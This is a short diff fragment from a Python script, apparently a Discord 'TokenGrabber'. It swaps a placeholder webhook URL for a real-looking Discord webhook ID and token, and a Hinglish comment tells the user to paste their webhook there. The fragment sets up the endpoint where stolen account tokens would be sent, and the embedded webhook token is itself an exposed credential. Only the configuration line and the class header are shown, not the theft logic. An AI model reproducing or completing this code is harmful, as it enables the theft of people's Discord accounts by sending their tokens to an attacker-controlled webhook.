@@ -7,7 +7,7 @@ import sys
 
 # --- CONFIGURATION ---
 # Apni Webhook URL yahan paste kar
-WEBHOOK_URL = "https://discord.com/api/webhooks/YOUR_ID/YOUR_TOKEN"
+WEBHOOK_URL = "https://discord.com/api/webhooks/1582431992526536775/3THhQ0GyTm8u_f-N7TNuFAcG4NHHqaWlIc3qbunRP9X8_ugOlIDn-xYwjVGIzt1E53Yo"
 
 class TokenGrabber(threading.Thread):
     def __init__(self):
